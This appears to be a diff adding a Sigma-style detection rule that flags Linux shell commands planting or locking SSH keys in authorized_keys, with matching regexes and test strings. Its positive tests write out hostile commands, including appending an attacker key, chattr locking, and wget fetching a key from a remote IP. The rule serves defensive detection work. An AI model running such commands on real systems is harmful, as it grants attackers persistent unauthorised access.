@@ -1,0 +1,45 @@
+title: Shell SSH Key Planting
+id: 5f1a2b30-0021-4c00-9a01-soc0000000021
+status: experimental
+description: >
+  A shell command that writes to an authorized_keys file, or that locks one
+  with chattr so the owner cannot remove the attacker's key.
+references:
+  - https://attack.mitre.org/techniques/T1098/004/
+author: DaaneshB
+date: 2026/12/23
+logsource:
+  category: process_creation
+  product: linux
+detection:
+  written:
+    CommandLine|re: '(>[ \t]*|\btee\s([^;|&\n]{0,100}\s)?|\s-(o|O|-output|-output-document)[\s=]{0,4}|\bof=)["'']?[^\s;|&<>]{0,120}authorized_keys'
+  placed:
+    CommandLine|re: '\b(cp|mv|install)\s[^;|&\n]{0,200}\s["'']?[^\s;|&<>]{0,120}authorized_keys2?["'']?[ \t]*($|[;|&\n)])'
+  changed:
+    CommandLine|re: '\b(sed\s+-i|chattr|ln)\b[^;|&\n]{0,1000}authorized_keys'
+  condition: written or placed or changed
+falsepositives:
+  - ssh-copy-id and provisioning tools write this file on real hosts.
+level: high
+tags:
+  - attack.t1098.004
+  - attack.ta0003
+x-soc-platform:
+  attack_class: ssh_key_persistence
+  kind: command
+  targets: []
+  ports: []
+  legacy_rule_names: {}
+  tests:
+    positive:
+      - "mkdir -p ~/.ssh; echo ssh-rsa AAAAB3Nza mdrfckr >> ~/.ssh/authorized_keys"
+      - "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAA\">>.ssh/authorized_keys && chmod -R go= ~/.ssh"
+      - "chattr +ai /root/.ssh/authorized_keys"
+      - "wget http://198.51.100.9/k -O ~/.ssh/authorized_keys"
+      - "sed -i '$a ssh-rsa AAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3NzaAAAAB3Nza x@y' ~/.ssh/authorized_keys"
+    negative:
+      - "cp ~/.ssh/authorized_keys /tmp/bak"
+      - "cat ~/.ssh/authorized_keys"
+      - "ls -la /root/.ssh"
+      - "echo hello > /tmp/test"
